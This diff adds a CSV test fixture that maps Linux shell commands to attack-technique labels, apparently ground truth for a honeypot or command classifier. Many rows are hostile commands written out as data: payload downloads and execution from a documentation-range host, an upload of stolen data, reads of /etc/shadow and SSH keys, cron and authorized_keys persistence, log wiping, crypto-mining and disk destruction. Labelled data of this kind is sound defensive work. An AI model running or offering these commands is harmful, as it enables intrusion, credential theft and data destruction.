@@ -1,0 +1,97 @@
+command,expected
+uname -a,system_information_discovery
+cat /proc/cpuinfo | grep name | wc -l,system_information_discovery;unclassified;unclassified
+lscpu | grep Model,system_information_discovery;unclassified
+cat /etc/os-release,system_information_discovery
+free -m,system_information_discovery
+nproc,system_information_discovery
+hostname,system_information_discovery
+whoami,user_identity_discovery
+id,user_identity_discovery
+w,user_identity_discovery
+last,user_identity_discovery
+cat /etc/passwd,account_enumeration
+ls /home,account_enumeration
+cat /etc/group,group_discovery
+cat /etc/shadow,os_credential_dumping
+sudo cat /etc/shadow,os_credential_dumping
+cat ~/.aws/credentials,credential_hunting
+cat /var/www/html/.env,credential_hunting
+grep -r password /var/www,credential_hunting
+"find / -name ""*.sql"" 2>/dev/null",credential_hunting
+ls -la ~/.ssh,private_key_hunting
+cat /root/.ssh/id_rsa,private_key_hunting
+find / -name id_rsa,private_key_hunting
+cat ~/.bash_history,history_hunting
+history,history_hunting
+ip a,network_configuration_discovery
+ifconfig,network_configuration_discovery
+cat /etc/resolv.conf,network_configuration_discovery
+curl ifconfig.me,network_configuration_discovery
+netstat -antp,network_connection_discovery
+ss -tulpn,network_connection_discovery
+ping -c 1 10.0.0.1,remote_system_discovery
+cat /etc/hosts,remote_system_discovery
+nmap -sS 10.0.0.0/24,remote_system_discovery
+ps aux,process_discovery
+ps aux | grep wazuh,process_discovery;security_software_discovery
+which wget,software_discovery
+command -v curl,software_discovery
+dpkg -l,software_discovery
+systemctl status sshd,system_service_discovery
+ls -la,file_and_directory_discovery
+ls /tmp,file_and_directory_discovery
+find / -type f -size +10M,file_and_directory_discovery
+pwd,file_and_directory_discovery
+cat readme.txt,file_inspection
+cat /proc/1/cgroup,virtualisation_check
+ls -la /.dockerenv,virtualisation_check
+cd /tmp && wget http://203.0.113.5/x.sh,unclassified;ingress_tool_transfer
+curl -O http://203.0.113.5/bot.arm7,ingress_tool_transfer
+tftp -g -r mips 203.0.113.5,ingress_tool_transfer
+git clone https://github.com/example/tool,ingress_tool_transfer
+chmod +x bot.arm7; ./bot.arm7,permission_modification;command_execution
+sh x.sh,command_execution
+/tmp/.x/kworker,command_execution
+python3 -c 'import pty;pty.spawn(\"/bin/bash\")',python_execution
+"cd ~; chattr -ia .ssh; lockr -ia .ssh",unclassified;permission_modification;unclassified
+"echo ""ssh-rsa AAAAB3Nza mdrfckr"">>.ssh/authorized_keys",ssh_key_persistence
+"(crontab -l; echo ""* * * * * /tmp/x"") | crontab -",cron_persistence;unclassified;cron_persistence
+crontab -l,cron_persistence
+systemctl enable miner.service,service_persistence
+"echo ""/tmp/x &"" >> /etc/rc.local",rc_script_persistence
+"echo ""curl http://x|sh"" >> ~/.bashrc",shell_config_persistence
+useradd -m -s /bin/bash support,account_creation
+"echo ""root:N3wPass!""|chpasswd",unclassified;account_manipulation
+passwd,account_manipulation
+sudo -l,sudo_abuse
+cat /etc/sudoers,sudo_abuse
+find / -perm -4000 2>/dev/null,setuid_discovery
+ls -la /var/run/docker.sock,container_escape
+unset HISTFILE,prevent_history_logging
+export HISTFILE=/dev/null,prevent_history_logging
+history -c,clear_history
+rm -rf ~/.bash_history,clear_history
+rm -rf /var/log/*,clear_logs
+echo > /var/log/wtmp,clear_logs
+rm -rf /tmp/x.sh,file_deletion
+mkdir /tmp/.x,hidden_artifacts
+iptables -F,disable_firewall
+ufw disable,disable_firewall
+setenforce 0,disable_security_tools
+pkill -9 aliyun-service,disable_security_tools
+ssh admin@10.20.0.15,lateral_movement_ssh
+sshpass -p 'secret' ssh root@10.0.0.5,lateral_movement_ssh
+ssh -D 1080 -N user@host,proxy_tunnel
+tar czf /tmp/data.tgz /var/www,archive_collection
+curl -F file=@/tmp/data.tgz http://203.0.113.9/up,exfiltration
+./xmrig -o stratum+tcp://pool.supportxmr.com:3333 -u 4ABC,cryptomining
+pkill -f kdevtmpfsi,cryptomining
+rm -rf /,data_destruction
+dd if=/dev/zero of=/dev/sda,data_destruction
+kill -9 -1,service_stop
+date,system_time_discovery
+cat /etc/login.defs,password_policy_discovery
+nohup ./kworker > /dev/null 2>&1 &,command_execution
+"bash -c ""uname -a; id""",system_information_discovery;user_identity_discovery
+echo $(whoami),user_identity_discovery;unclassified
